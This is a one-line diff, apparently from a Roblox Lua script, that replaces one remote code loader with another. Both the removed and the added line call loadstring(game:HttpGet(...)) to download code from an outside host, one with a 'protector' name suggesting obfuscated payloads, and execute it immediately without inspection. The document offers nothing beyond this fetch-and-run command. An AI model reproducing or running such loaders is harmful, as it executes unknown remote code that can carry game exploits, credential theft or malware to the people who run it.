@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("https://encrypt-x.pages.dev/Scripts?Id=6580426911849"))("6580426911849")
+loadstring(game:HttpGet("https://orrxl4-protector.com/api/raw?id=c4scdl6h"))()
